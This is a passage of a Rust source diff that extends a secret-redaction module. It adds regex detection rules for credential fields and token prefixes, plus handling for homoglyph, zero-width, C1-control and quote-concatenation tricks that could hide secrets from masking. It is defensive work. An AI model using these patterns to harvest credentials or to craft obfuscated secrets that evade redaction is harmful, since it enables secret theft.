@@ -20,6 +20,18 @@ macro_rules! credential_start {
 }
 pub(crate) use credential_start;
 
+/// Whitespace-free quote-concatenation value alternatives (`""SECRET""`,
+/// `''SECRET''`, `""SECRET`, `\"\"SECRET\"\"`, H89-01). Keeping each quote
+/// style's continuation separate prevents a single-quoted or JSON-escaped
+/// secret (`{"cmd":"token='secret'","next":"ok"}`) from crossing the outer
+/// JSON quote boundary, and excluding whitespace and `,` from quoted
+/// segments keeps `grep "token=" "$file"` and compact JSON `","` intact.
+macro_rules! quoted_concat_value_alt {
+    () => {
+        r#"(?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?\\"[^"\r\n\s,]*?\\"(?:\\"[^"\r\n\s,]*?\\"|[^\s;&|<>"',\[\]{}()\\]+)+|(?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?"[^"\r\n\s,]*"(?:"[^"\r\n\s,]*"|[^\s;&|<>"',\[\]{}()\\]+)+|(?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?'[^'\r\n\s,]*'(?:'[^'\r\n\s,]*'|[^\s;&|<>"',\[\]{}()\\]+)+"#
+    };
+}
+
 /// Canonical secret token rules anchored at `credential_start!()`, drawn from
 /// `crate::secret_corpus` so Zone 1, Zone 2, and Zone 3 never drift (BUG-014-09).
 static CANONICAL_TOKEN_RULES_COMPILED: LazyLock<Vec<(&'static str, Regex)>> = LazyLock::new(|| {
@@ -65,7 +77,9 @@ static SECRET_FIELD_RULE: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(concat!(
         r"(?i)(",
         credential_start!(),
-        r#"([a-z0-9_.-]*(?:token|password|passwd|secret|api[_-]?key|access[_-]?key|credential)[a-z0-9_.-]*|[a-z0-9_.-]*pass\b|(?:api|access|secret|private|signing|encryption|master)[ \t]+key|(?:auth|access|refresh|session|bearer|csrf|reset|api)[ \t]+token|client[ \t]+secret|pass[ \t]+word)\s*[=:]\s*)(\\"[^"\r\n]*?\\"|(?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?(?:"[^"\r\n]*"|'[^'\r\n]*')|[^\s;&|<>"']+)"#,
+        r#"([a-z0-9_.-]*(?:token|password|passwd|secret|api[_-]?key|access[_-]?key|credential)[a-z0-9_.-]*|[a-z0-9_.-]*pass\b|(?:api|access|secret|private|signing|encryption|master)[ \t]+key|(?:auth|access|refresh|session|bearer|csrf|reset|api)[ \t]+token|client[ \t]+secret|pass[ \t]+word)\s*[=:]\s*)("#,
+        quoted_concat_value_alt!(),
+        r#"|\\"[^"\r\n]*?\\"|(?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?(?:"[^"\r\n]*"|'[^'\r\n]*')|[^\s;&|<>"']+)"#,
     ))
     .expect("static secret field rule")
 });
@@ -77,7 +91,9 @@ static SECRET_FIELD_RULE_KEEP: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(concat!(
         r"(?i)(",
         credential_start!(),
-        r#"([a-z0-9_.-]*(?:token|password|passwd|secret|api[_-]?key|access[_-]?key|credential)[a-z0-9_.-]*|[a-z0-9_.-]*pass\b|(?:api|access|secret|private|signing|encryption|master)[ \t]+key|(?:auth|access|refresh|session|bearer|csrf|reset|api)[ \t]+token|client[ \t]+secret|pass[ \t]+word)\s*[=:]\s*)(\\"[^"\r\n]*?\\"|(?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?(?:"[^"\r\n]*"|'[^'\r\n]*')|[^\s;&|<>"',\[\]{}]+)"#,
+        r#"([a-z0-9_.-]*(?:token|password|passwd|secret|api[_-]?key|access[_-]?key|credential)[a-z0-9_.-]*|[a-z0-9_.-]*pass\b|(?:api|access|secret|private|signing|encryption|master)[ \t]+key|(?:auth|access|refresh|session|bearer|csrf|reset|api)[ \t]+token|client[ \t]+secret|pass[ \t]+word)\s*[=:]\s*)("#,
+        quoted_concat_value_alt!(),
+        r#"|\\"[^"\r\n]*?\\"|(?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?(?:"[^"\r\n]*"|'[^'\r\n]*')|[^\s;&|<>"',\[\]{}]+)"#,
     ))
     .expect("static secret field keep rule")
 });
@@ -109,7 +125,9 @@ static SECRET_FLAG_RULE: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(concat!(
         r"(?i)((?:",
         credential_start!(),
-        r#")?--(?:token|password|passwd|secret|api-key|access-key|credential)\s+)(\\"[^"\r\n]*?\\"|"[^"\r\n]*"|'[^'\r\n]*'|[^\s;&|<>"']+)"#,
+        r#")?--(?:token|password|passwd|secret|api-key|access-key|credential)\s+)("#,
+        quoted_concat_value_alt!(),
+        r#"|\\"[^"\r\n]*?\\"|"[^"\r\n]*"|'[^'\r\n]*'|[^\s;&|<>"']+)"#,
     ))
     .expect("static secret flag rule")
 });
@@ -182,7 +200,7 @@ static FAST_CONTENT_PRECHECK: LazyLock<RegexSet> = LazyLock::new(|| {
         r"(?:AKIA|ASIA)[0-9A-Z]{16}",
         r"(?i)(?:sk|rk)_live_",
         r"(?i)sk-[A-Za-z0-9_-]{12}",
-        r"github_pat_|gh[pousr]_|glpat-|AIza|xox[abprse]-|xoxe\.|xapp-|dckr_pat_|AGE-SECRET-KEY-1|hf_|npm_|pypi-|eyJ",
+        r"github_pat_|gh[pousr]_|glpat-|AIza|xox[abprse]-|xoxe\.|xapp-|dckr_pat_|AGE-SECRET-KEY-1|hf_|npm_|pypi-|pdl_ntfset_|pdl_(?:live|sdbx)_apikey_|eyJ",
         r"\$argon2|\$2[aby]\$",
         r"(?i)(?:bearer|basic)",
         r"(?i)(?:token|password|passwd|passphrase|pass\b|pass[ \t]+word|secret|api[_ \t-]?key|access[_ \t-]?key|secret[_ \t-]?key|private[_ \t-]?key|signing[_ \t-]?key|encryption[_ \t-]?key|master[_ \t-]?key|credential|authorization|cookie|privatekey|hmac[_-]?key|hmackey|admin[_-]?bearer)",
@@ -190,6 +208,7 @@ static FAST_CONTENT_PRECHECK: LazyLock<RegexSet> = LazyLock::new(|| {
         r"(?i)(?:https?|wss?|ftp|ftps|smtps?):(?:\\|/\\|\\/)[^\s/]*@",
         r"//[^\s/\\:@]*:[^\s/\\]+@",
         r#"(?i)[?&][^\s=&"'<>]*(?:token|password|passwd|secret|key|signature|credential|code)[^\s=&"'<>]*="#,
+        r"(?i)%5b[^\s=]*%5d[ \t]*[=:]",
     ])
     .expect("static fast content precheck")
 });
@@ -205,38 +224,34 @@ static FAST_REPLAY_PRECHECK: LazyLock<RegexSet> = LazyLock::new(|| {
         r"(?:AKIA|ASIA)[0-9A-Z]{16}",
         r"(?i)(?:sk|rk)_live_",
         r"(?i)sk-[A-Za-z0-9_-]{12}",
-        r"github_pat_|gh[pousr]_|glpat-|AIza|xox[abprse]-|xoxe\.|xapp-|dckr_pat_|AGE-SECRET-KEY-1|hf_|npm_|pypi-|eyJ",
+        r"github_pat_|gh[pousr]_|glpat-|AIza|xox[abprse]-|xoxe\.|xapp-|dckr_pat_|AGE-SECRET-KEY-1|hf_|npm_|pypi-|pdl_ntfset_|pdl_(?:live|sdbx)_apikey_|eyJ",
         r"\$argon2|\$2[aby]\$",
         r"(?i)(?:bearer|basic|pass|secret|key|token|auth|cookie|cred|hmac|private|signature)",
         r"://[^\s/]+@",
         r"(?i)(?:https?|wss?|ftp|ftps|smtps?):(?:\\|/\\|\\/)[^\s/]*@",
         r"//[^\s/\\:@]*:[^\s/\\]+@",
         r#"(?i)[?&][^\s=&"'<>]*(?:token|password|passwd|secret|key|signature|credential|code)[^\s=&"'<>]*="#,
+        r"(?i)%5b[^\s=]*%5d[ \t]*[=:]",
     ])
     .expect("static fast replay precheck")
 });
 
 /// Returns `true` for invisible obfuscation characters stripped from scan
-/// views: zero-width/bidi/format/tag characters from
-/// [`crate::secret_corpus::is_zero_width`], Unicode combining diacritical marks,
-/// variation selectors, and bidi controls.
+/// views: zero-width/bidi/format/variation-selector/filler/tag characters from
+/// [`crate::secret_corpus::is_zero_width`], C1 controls (`U+0080..=U+009F`),
+/// non-breaking space (`U+00A0`), and Unicode combining diacritical marks.
 #[inline]
 pub fn is_obfuscation_invisible(c: char) -> bool {
     crate::secret_corpus::is_zero_width(c)
         || matches!(
             c,
-            '\u{0300}'..='\u{036F}'
+            '\u{0080}'..='\u{009F}'
+                | '\u{00A0}'
+                | '\u{0300}'..='\u{036F}'
                 | '\u{1AB0}'..='\u{1AFF}'
                 | '\u{1DC0}'..='\u{1DFF}'
                 | '\u{20D0}'..='\u{20FF}'
                 | '\u{FE20}'..='\u{FE2F}'
-                | '\u{FE00}'..='\u{FE0F}'
-                | '\u{E0100}'..='\u{E01EF}'
-                | '\u{202A}'..='\u{202E}'
-                | '\u{2066}'..='\u{2069}'
-                | '\u{200E}'
-                | '\u{200F}'
-                | '\u{061C}'
         )
 }
 
@@ -282,22 +297,28 @@ pub fn is_cross_element_token_continuation(s: &str) -> bool {
     true
 }
 
+#[inline]
+fn has_obfuscation_chars(text: &str) -> bool {
+    text.as_bytes()
+        .iter()
+        .any(|&b| matches!(b, 0x00 | 0x08 | 0x0b | 0x0c | 0x1b))
+        || has_bare_cr(text)
+        || (!text.is_ascii() && text.chars().any(is_obfuscation_or_fullwidth))
+}
+
+#[inline]
+fn has_confusable_chars(text: &str) -> bool {
+    !text.is_ascii() && text.chars().any(|c| fold_confusable_char(c) != c)
+}
+
 /// Fast O(n) precheck for `replay_mask::mask_stream`: returns `false` ONLY
 /// when `text` provably cannot be modified by `redact_json` / `redact_text_with_keys`
-/// under `keys`. Any unicode escape (`\u`), zero-width character, built-in
-/// token/key pattern, or custom configured key causes `true` (safe fallback to
-/// full structural redaction).
+/// under `keys`. Any unicode escape (`\u`), zero-width/filler/C1/control/ANSI
+/// obfuscation, bare CR, confusable homoglyph, built-in token/key pattern, or
+/// custom configured key causes `true` (safe fallback to full structural
+/// redaction).
 pub fn may_contain_sensitive_content(text: &str, keys: &[String]) -> bool {
-    if text.contains("\\u")
-        || text.contains('\0')
-        || text.contains('\x08')
-        || text.contains("\x1b[")
-        || text.contains("\x1b]")
-        || (!text.is_ascii()
-            && text
-                .chars()
-                .any(|c| is_obfuscation_or_fullwidth(c) || fold_confusable_char(c) != c))
-    {
+    if text.contains("\\u") || has_obfuscation_chars(text) || has_confusable_chars(text) {
         return true;
     }
     if FAST_REPLAY_PRECHECK.is_match(text) {
@@ -451,7 +472,7 @@ impl ReversedRloView {
 }
 
 fn reverse_cleaned_slice(input: &str, base_offset: usize) -> Option<ReversedRloView> {
-    let view = build_obfuscation_view(input, false, false);
+    let view = build_obfuscation_view(input, false, false, false);
     let clean = view.as_str();
     if clean.is_empty() {
         return None;
@@ -543,13 +564,17 @@ fn build_obfuscation_view<'a>(
     input: &'a str,
     apply_backspace: bool,
     strip_bare_cr: bool,
+    fold_confusables: bool,
 ) -> ObfuscationCleanView<'a> {
     let bytes = input.as_bytes();
-    let has_ctrl = bytes.contains(&0)
-        || bytes.contains(&0x08)
-        || bytes.contains(&0x1b)
+    let has_ctrl = bytes
+        .iter()
+        .any(|&b| matches!(b, 0x00 | 0x08 | 0x0b | 0x0c | 0x1b))
         || (strip_bare_cr && has_bare_cr(input));
-    let has_obf = !input.is_ascii() && input.chars().any(is_obfuscation_or_fullwidth);
+    let has_obf = !input.is_ascii()
+        && input.chars().any(|c| {
+            is_obfuscation_or_fullwidth(c) || (fold_confusables && fold_confusable_char(c) != c)
+        });
     if !has_ctrl && !has_obf {
         return ObfuscationCleanView {
             text: Cow::Borrowed(input),
@@ -564,7 +589,7 @@ fn build_obfuscation_view<'a>(
     let mut idx = 0;
     while idx < bytes.len() {
         let b = bytes[idx];
-        if b == 0 {
+        if matches!(b, 0x00 | 0x0b | 0x0c) {
             stripped_any = true;
             idx += 1;
             continue;
@@ -591,6 +616,11 @@ fn build_obfuscation_view<'a>(
             idx += esc_len;
             continue;
         }
+        if let Some(c1_len) = crate::secret_corpus::c1_escape_len(input, idx) {
+            stripped_any = true;
+            idx += c1_len;
+            continue;
+        }
         let ch = input[idx..].chars().next().expect("idx < input.len()");
         let len = ch.len_utf8();
         if is_obfuscation_invisible(ch) {
@@ -601,6 +631,12 @@ fn build_obfuscation_view<'a>(
         let end = idx + len;
         let out_ch = if let Some(folded) = fold_fullwidth_ascii(ch) {
             stripped_any = true;
+            folded
+        } else if fold_confusables {
+            let folded = fold_confusable_char(ch);
+            if folded != ch {
+                stripped_any = true;
+            }
             folded
         } else {
             ch
@@ -627,15 +663,19 @@ fn build_obfuscation_view<'a>(
 }
 
 pub(crate) fn strip_obfuscation_view(input: &str) -> ObfuscationCleanView<'_> {
-    build_obfuscation_view(input, false, false)
+    build_obfuscation_view(input, false, false, false)
+}
+
+pub(crate) fn strip_obfuscation_and_fold_view(input: &str) -> ObfuscationCleanView<'_> {
+    build_obfuscation_view(input, false, false, true)
 }
 
 pub(crate) fn backspace_resolved_view(input: &str) -> ObfuscationCleanView<'_> {
-    build_obfuscation_view(input, true, false)
+    build_obfuscation_view(input, true, false, false)
 }
 
 pub(crate) fn bare_cr_stripped_view(input: &str) -> ObfuscationCleanView<'_> {
-    build_obfuscation_view(input, false, true)
+    build_obfuscation_view(input, false, true, false)
 }
 
 /// Mask canonical password hashes first, then canonical secret tokens
@@ -723,6 +763,16 @@ fn mask_canonical_tokens_and_hashes(text: &str) -> String {
     if view.is_modified() {
         collect_token_spans(view.as_str(), &|s, e| view.orig_span(s, e), &mut spans);
     }
+    if has_confusable_chars(&text) {
+        let fold_view = strip_obfuscation_and_fold_view(&text);
+        if fold_view.is_modified() {
+            collect_token_spans(
+                fold_view.as_str(),
+                &|s, e| fold_view.orig_span(s, e),
+                &mut spans,
+            );
+        }
+    }
     if text.contains('\x08') {
         let bs_view = backspace_resolved_view(&text);
         if bs_view.is_modified() {
@@ -770,20 +820,24 @@ fn replace_sorted_spans(text: &str, spans: Vec<(usize, usize)>, replacement: &st
     out
 }
 
-/// Unquote `"..."`, `'...'`, or JSON-escaped `\"...\"` and report whether it
-/// was single-quoted.
+/// Unquote a single `"..."`, `'...'`, or JSON-escaped `\"...\"` literal and
+/// report whether it was single-quoted. Concatenated quote tokens such as
+/// `""SECRET""`, `''SECRET''`, or `""SECRET` are returned unsplit as
+/// `("", value, "", false)` so callers never strip outer quotes off a
+/// multi-segment concatenation or misclassify it as single-quoted/blank.
 fn split_value_quotes(value: &str) -> (&str, &str, &str, bool) {
     if value.len() >= 4 && value.starts_with("\\\"") && value.ends_with("\\\"") {
-        return ("\\\"", &value[2..value.len() - 2], "\\\"", false);
+        let inner = &value[2..value.len() - 2];
+        if !inner.contains('"') {
+            return ("\\\"", inner, "\\\"", false);
+        }
     }
     for quote in ['"', '\''] {
         if value.len() >= 2 && value.starts_with(quote) && value.ends_with(quote) {
-            return (
-                &value[..1],
-                &value[1..value.len() - 1],
-                &value[value.len() - 1..],
-                quote == '\'',
-            );
+            let inner = &value[1..value.len() - 1];
+            if !inner.contains(quote) {
+                return (&value[..1], inner, &value[value.len() - 1..], quote == '\'');
+            }
         }
     }
     ("", value, "", false)
@@ -1174,7 +1228,10 @@ fn redact_text_inner(input: &str, operators: Operators) -> String {
     // comma-joined assignment (`KEY=a,b`) — avoids heap allocation and regex
     // scans on millions of short audit/telemetry strings.
     let needs_containers = input.contains([':', '='])
-        && (input.contains(['[', '{', ',']) || input.contains('\n') || input.contains("\\n"));
+        && (input.contains(['[', '{', ','])
+            || input.contains(['\n', '\r'])
+            || input.contains("\\n")
+            || input.contains("\\r"));
     let text: Cow<'_, str> = if needs_containers {
         let built_in = RedactionContext::new(&[]);
         let container_policy = match operators {
@@ -1211,14 +1268,9 @@ fn redact_text_inner(input: &str, operators: Operators) -> String {
         Cow::Borrowed(input)
     };
     // Fast path when no content rule can match and no zero-width/combining/
-    // variation-selector/bidi/fullwidth/NUL/backspace/ANSI/confusable obfuscation exists.
-    let has_obf = text.contains('\0')
-        || text.contains('\x08')
-        || text.contains("\x1b[")
-        || text.contains("\x1b]")
-        || has_bare_cr(&text)
-        || (!text.is_ascii() && text.chars().any(is_obfuscation_or_fullwidth));
-    let has_confusable = !text.is_ascii() && text.chars().any(|c| fold_confusable_char(c) != c);
+    // variation-selector/filler/C1/bidi/fullwidth/NUL/backspace/ANSI/confusable obfuscation exists.
+    let has_obf = has_obfuscation_chars(&text);
+    let has_confusable = has_confusable_chars(&text);
     if !has_obf && !has_confusable && !FAST_CONTENT_PRECHECK.is_match(&text) {
         return text.into_owned();
     }
@@ -1232,11 +1284,12 @@ fn redact_text_inner(input: &str, operators: Operators) -> String {
     let text = mask_canonical_tokens_and_hashes(&text);
     let built_in = RedactionContext::new(&[]);
     // 2b. Obfuscated headers/fields/PEM/cookies/URLs/queries with interleaved
-    // ANSI CSI/OSC, `\x08` backspace, `\0`, zero-width/combining/VS/bidi, or
-    // fullwidth ASCII (R13-02, R14-03, R16-01, R17-05). Run BEFORE raw
-    // field rules so `;`/whitespace/quotes inside ANSI sequences cannot split a
-    // secret value and leave the tail unmasked.
-    let text = if has_obf {
+    // ANSI CSI/OSC, C1 escapes, `\x08` backspace, `\0`, zero-width/combining/
+    // VS/filler/bidi, fullwidth ASCII, or combined homoglyphs (R13-02,
+    // R14-03, R16-01, R17-05, H12-10). Run BEFORE raw field rules so
+    // `;`/whitespace/quotes inside ANSI sequences cannot split a secret value
+    // and leave the tail unmasked.
+    let text = if has_obf || has_confusable {
         mask_obfuscated_spans(&text, &built_in, operators)
     } else {
         text
@@ -1308,6 +1361,16 @@ fn redact_text_inner(input: &str, operators: Operators) -> String {
             format!("{}{masked}", &caps[1])
         })
         .into_owned();
+    // 4b. Multiline secret assignments (triple-quoted `"""`/`'''`/`\"\"\"`,
+    // backtick strings, and heredocs `<<EOF`, NEW-H39-02). Run BEFORE
+    // `quoted_fields` and `SECRET_FIELD_RULE` so `""` at the start of `"""`
+    // never gets sliced off leaving the multiline secret verbatim.
+    let text = mask_multiline_secret_assignments(&text, &built_in, operators);
+    // 4c. Bracket-indexed and URL-encoded secret key chains (`auth[token]=VAL`,
+    // `env['SECRET_KEY']=VAL`, `auth%5Btoken%5D=VAL`, NEW-H39-01).
+    let text = mask_bracketed_secret_assignments(&text, &built_in, operators);
+    // 4d. XML secret-named tags (`<api_key>VAL</api_key>`, H89-03).
+    let text = mask_xml_secret_tags(&text, &built_in, operators);
     // A field under a quoted name, at any depth of JSON escaping (R3-names,
     // review #27158), by the one predicate every path uses.
     let text = match quoted_fields::mask_quoted_fields(&text, &built_in, operators) {
@@ -1403,7 +1466,7 @@ fn redact_text_inner(input: &str, operators: Operators) -> String {
     };
     // 5b. Homoglyph-obfuscated secret field names (`pаssword=`, `tоken=`, R2-2).
     let text = if has_confusable {
-        mask_homoglyph_secret_fields(&text, operators)
+        mask_homoglyph_secret_fields(&text, &built_in, operators)
     } else {
         text
     };
@@ -1562,14 +1625,14 @@ fn collect_obfuscated_spans(
     operators: Operators,
     clean: &str,
     map_span: &dyn Fn(usize, usize) -> (usize, usize),
+    require_modified_span: bool,
     spans: &mut Vec<(usize, usize)>,
 ) {
-    // On Judge surfaces (`Operators::Keep`), skip matches whose original
-    // slice holds no obfuscation characters so benign combining marks or
-    // fullwidth punctuation elsewhere in a file cannot alter shell-safe
-    // field rules for unrelated plain assignments.
+    // On Judge surfaces (`Operators::Keep`) or confusable-folded scans, skip
+    // matches whose original slice holds no obfuscation characters so benign
+    // combining marks/Cyrillic text elsewhere cannot alter unrelated raw rules.
     let skip_unobfuscated_keep = |s: usize, e: usize| -> bool {
-        if operators != Operators::Keep {
+        if operators != Operators::Keep && !require_modified_span {
             return false;
         }
         let (os, oe) = map_span(s, e);
@@ -1629,6 +1692,9 @@ fn collect_obfuscated_spans(
         else {
             continue;
         };
+        if clean[key_m.end()..val_m.start()].contains(['\n', '\r']) {
+            continue;
+        }
         if skip_unobfuscated_keep(whole.start(), whole.end()) {
             continue;
         }
@@ -1844,8 +1910,23 @@ fn mask_obfuscated_spans(text: &str, context: &RedactionContext, operators: Oper
             operators,
             strip_view.as_str(),
             &|s, e| strip_view.orig_span(s, e),
+            false,
             &mut spans,
         );
+    }
+    if has_confusable_chars(text) {
+        let fold_view = strip_obfuscation_and_fold_view(text);
+        if fold_view.is_modified() {
+            collect_obfuscated_spans(
+                text,
+                context,
+                operators,
+                fold_view.as_str(),
+                &|s, e| fold_view.orig_span(s, e),
+                true,
+                &mut spans,
+            );
+        }
     }
     if text.contains('\x08') {
         let bs_view = backspace_resolved_view(text);
@@ -1856,6 +1937,7 @@ fn mask_obfuscated_spans(text: &str, context: &RedactionContext, operators: Oper
                 operators,
                 bs_view.as_str(),
                 &|s, e| bs_view.orig_span(s, e),
+                false,
                 &mut spans,
             );
         }
@@ -1869,6 +1951,7 @@ fn mask_obfuscated_spans(text: &str, context: &RedactionContext, operators: Oper
                 operators,
                 cr_view.as_str(),
                 &|s, e| cr_view.orig_span(s, e),
+                false,
                 &mut spans,
             );
         }
@@ -1880,6 +1963,7 @@ fn mask_obfuscated_spans(text: &str, context: &RedactionContext, operators: Oper
             operators,
             &rlo.text,
             &|s, e| rlo.orig_span(s, e),
+            false,
             &mut spans,
         );
     }
@@ -1891,59 +1975,39 @@ fn mask_obfuscated_spans(text: &str, context: &RedactionContext, operators: Oper
     }
 }
 
-/// Build a confusable-folded string mapped back to original UTF-8 byte spans.
-/// Returns `None` when no character changes under [`crate::secret_corpus::fold_confusable_ascii`].
-fn fold_confusables_view(text: &str) -> Option<(String, Vec<usize>, Vec<usize>)> {
-    if text.is_ascii() {
-        return None;
-    }
-    let mut folded = String::with_capacity(text.len());
-    let mut starts = Vec::with_capacity(text.len());
-    let mut ends = Vec::with_capacity(text.len());
-    let mut changed = false;
-    for (orig_start, ch) in text.char_indices() {
-        let orig_end = orig_start + ch.len_utf8();
-        let mapped = fold_confusable_char(ch);
-        if mapped != ch {
-            changed = true;
-        }
-        let mut buf = [0u8; 4];
-        let encoded = mapped.encode_utf8(&mut buf);
-        folded.push_str(encoded);
-        for _ in 0..encoded.len() {
-            starts.push(orig_start);
-            ends.push(orig_end);
-        }
-    }
-    changed.then_some((folded, starts, ends))
-}
-
 /// Mask secret-named fields whose names contain Cyrillic/Greek homoglyphs
-/// (`pаssword=secret`, `tоken: secret`, R2-2).
-fn mask_homoglyph_secret_fields(text: &str, operators: Operators) -> String {
-    let Some((folded, starts, ends)) = fold_confusables_view(text) else {
+/// (`pаssword=secret`, `tоken: secret`, `pаss\u{200b}word=secret`, R2-2, H12-10).
+fn mask_homoglyph_secret_fields(
+    text: &str,
+    context: &RedactionContext,
+    operators: Operators,
+) -> String {
+    let view = strip_obfuscation_and_fold_view(text);
+    if !view.is_modified() {
         return text.to_owned();
-    };
+    }
+    let folded = view.as_str();
     let rule = match operators {
         Operators::Mask => &*SECRET_FIELD_RULE,
         Operators::Keep => &*SECRET_FIELD_RULE_KEEP,
     };
     let mut spans = Vec::new();
-    for caps in rule.captures_iter(&folded) {
+    for caps in rule.captures_iter(folded) {
         let (Some(key_m), Some(val_m)) = (caps.get(2), caps.get(3)) else {
             continue;
         };
+        if folded[key_m.end()..val_m.start()].contains(['\n', '\r']) {
+            continue;
+        }
         let key = key_m.as_str();
         if should_skip_secret_field_key(key) {
             continue;
         }
-        let orig_k_start = starts[key_m.start()];
-        let orig_k_end = ends[key_m.end() - 1];
+        let (orig_k_start, orig_k_end) = view.orig_span(key_m.start(), key_m.end());
         if &text[orig_k_start..orig_k_end] == key {
             continue;
         }
-        let orig_v_start = starts[val_m.start()];
-        let orig_v_end = ends[val_m.end() - 1];
+        let (orig_v_start, orig_v_end) = view.orig_span(val_m.start(), val_m.end());
         let raw_val = &text[orig_v_start..orig_v_end];
         let (open, inner, _, single_quoted) = split_value_quotes(raw_val);
         let effective_inner = if open.is_empty() {
@@ -1973,19 +2037,16 @@ fn mask_homoglyph_secret_fields(text: &str, operators: Operators) -> String {
         )
         .expect("static homoglyph quoted field rule")
     });
-    let built_in = RedactionContext::new(&[]);
-    for caps in HOMOGLYPH_QUOTED_FIELD_RULE.captures_iter(&folded) {
+    for caps in HOMOGLYPH_QUOTED_FIELD_RULE.captures_iter(folded) {
         let (Some(key_m), Some(val_m)) = (caps.get(1), caps.get(3)) else {
             continue;
         };
         let key = key_m.as_str();
-        let orig_k_start = starts[key_m.start()];
-        let orig_k_end = ends[key_m.end() - 1];
+        let (orig_k_start, orig_k_end) = view.orig_span(key_m.start(), key_m.end());
         if &text[orig_k_start..orig_k_end] == key {
             continue;
         }
-        let orig_v_start = starts[val_m.start()];
-        let orig_v_end = ends[val_m.end() - 1];
+        let (orig_v_start, orig_v_end) = view.orig_span(val_m.start(), val_m.end());
         let raw_val = &text[orig_v_start..orig_v_end];
         let (_, inner, _, single_quoted) = split_value_quotes(raw_val);
         if inner.is_empty() || crate::secret_corpus::is_redaction_marker(inner) {
@@ -2002,7 +2063,7 @@ fn mask_homoglyph_secret_fields(text: &str, operators: Operators) -> String {
         } else {
             quoted_fields::ValueKind::Text
         };
-        if !quoted_fields::masks_field(key, kind, &built_in) {
+        if !quoted_fields::masks_field(key, kind, context) {
             continue;
         }
         if operators == Operators::Keep
@@ -2023,13 +2084,996 @@ fn mask_homoglyph_secret_fields(text: &str, operators: Operators) -> String {
     }
 }
 
+/// Bracket-indexed secret assignments (`auth[token]=VAL`, `env['SECRET_KEY']=VAL`,
+/// `user[credentials][secret]=VAL`, NEW-H39-01).
+static BRACKETED_SECRET_RULE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(concat!(
+        r"(?i)(",
+        credential_start!(),
+        r#"([a-z0-9_.-]+)((?:\[(?:\\*["'][^"'\r\n\[\]]+\\*["']|[^\]\r\n\[\]=]+)\])+)[ \t]*([=:])[ \t]*)("#,
+        quoted_concat_value_alt!(),
+        r#"|\\"[^"\r\n]*?\\"|(?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?(?:"[^"\r\n]*"|'[^'\r\n]*')|[^\s;&|<>"']+)"#,
+    ))
+    .expect("static bracketed secret rule")
+});
+
+/// Judge-surface (`Operators::Keep`) variant of [`BRACKETED_SECRET_RULE`].
+static BRACKETED_SECRET_RULE_KEEP: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(concat!(
+        r"(?i)(",
+        credential_start!(),
+        r#"([a-z0-9_.-]+)((?:\[(?:\\*["'][^"'\r\n\[\]]+\\*["']|[^\]\r\n\[\]=]+)\])+)[ \t]*([=:])[ \t]*)("#,
+        quoted_concat_value_alt!(),
+        r#"|\\"[^"\r\n]*?\\"|(?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?(?:"[^"\r\n]*"|'[^'\r\n]*')|[^\s;&|<>"',\[\]{}]+)"#,
+    ))
+    .expect("static bracketed secret keep rule")
+});
+
+/// URL-encoded bracket-indexed secret assignments (`auth%5Btoken%5D=VAL`,
+/// `user%5Bcredentials%5D%5Bsecret%5D=VAL`, NEW-H39-01).
+static URLENCODED_BRACKETED_SECRET_RULE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(concat!(
+        r"(?i)(",
+        credential_start!(),
+        r#"([a-z0-9_.-]+)((?:%5b(?:[^%&"'\s\[\]=]|%(?:[0-46-9a-f][0-9a-f]|5[0-9acef]))+%5d)+)[ \t]*([=:])[ \t]*)("#,
+        quoted_concat_value_alt!(),
+        r#"|\\"[^"\r\n]*?\\"|(?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?(?:"[^"\r\n]*"|'[^'\r\n]*')|[^\s;&|<>"']+)"#,
+    ))
+    .expect("static urlencoded bracketed secret rule")
+});
+
+/// Judge-surface (`Operators::Keep`) variant of [`URLENCODED_BRACKETED_SECRET_RULE`].
+static URLENCODED_BRACKETED_SECRET_RULE_KEEP: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(concat!(
+        r"(?i)(",
+        credential_start!(),
+        r#"([a-z0-9_.-]+)((?:%5b(?:[^%&"'\s\[\]=]|%(?:[0-46-9a-f][0-9a-f]|5[0-9acef]))+%5d)+)[ \t]*([=:])[ \t]*)("#,
+        quoted_concat_value_alt!(),
+        r#"|\\"[^"\r\n]*?\\"|(?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?(?:"[^"\r\n]*"|'[^'\r\n]*')|[^\s;&|<>"',\[\]{}]+)"#,
+    ))
+    .expect("static urlencoded bracketed secret keep rule")
+});
+
+/// Opening of a triple-quoted secret assignment (`"""`, `'''`, or JSON-escaped
+/// `\"\"\"`, with optional Python prefix, NEW-H39-02).
+static TRIPLE_QUOTE_FIELD_OPEN: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(concat!(
+        r#"(?i)(?:\\*["']([a-z0-9_.-]+(?:[ \t]+[a-z0-9_.-]+){0,2})\\*["']|"#,
+        credential_start!(),
+        r#"([a-z0-9_.-]+(?:\[(?:\\*["'][^"'\r\n\[\]]+\\*["']|[^\]\r\n\[\]=]+)\])+|[a-z0-9_.-]+|(?:api|access|secret|private|signing|encryption|master)[ \t]+key|(?:auth|access|refresh|session|bearer|csrf|reset|api)[ \t]+token|client[ \t]+secret|pass[ \t]+word))[ \t]*([=:])[ \t]*((?:[rR][bBfF]|[bBfF][rR]|[rRbBuUfF])?(\\"\\"\\"|"""|'''))"#,
+    ))
+    .expect("static triple quote field open")
+});
+
+/// Opening of a backtick-quoted secret assignment (`` api_key = `...` ``, NEW-H39-02).
+static BACKTICK_FIELD_OPEN: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(concat!(
+        r#"(?i)(?:\\*["']([a-z0-9_.-]+(?:[ \t]+[a-z0-9_.-]+){0,2})\\*["']|"#,
+        credential_start!(),
